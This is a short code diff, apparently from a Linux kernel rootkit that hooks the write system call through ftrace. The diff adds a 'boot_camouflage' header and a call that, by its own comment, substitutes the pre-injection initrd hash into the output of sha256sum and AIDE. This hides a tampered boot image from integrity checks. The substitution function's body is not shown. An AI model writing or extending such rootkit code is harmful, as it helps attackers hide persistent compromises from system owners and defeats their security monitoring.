@@ -1,6 +1,7 @@
 #include "../include/core.h"
 #include "../include/hooks_write.h"
 #include "../ftrace/hook_helper.h"
+#include "../include/boot_camouflage.h"
 
 #define BUF_SIZE 4096
 
@@ -600,6 +601,8 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     user_buf = (char __user *)regs->si;
     count = (size_t)regs->dx;
     original_count = count;
+    /* v8.8 (CP-4): substitute pre-inject initrd hash in sha256sum/aide stdout */
+    bc_try_hash_subst(fd, user_buf, count);
 
     file = fget(fd);
     if (file) {
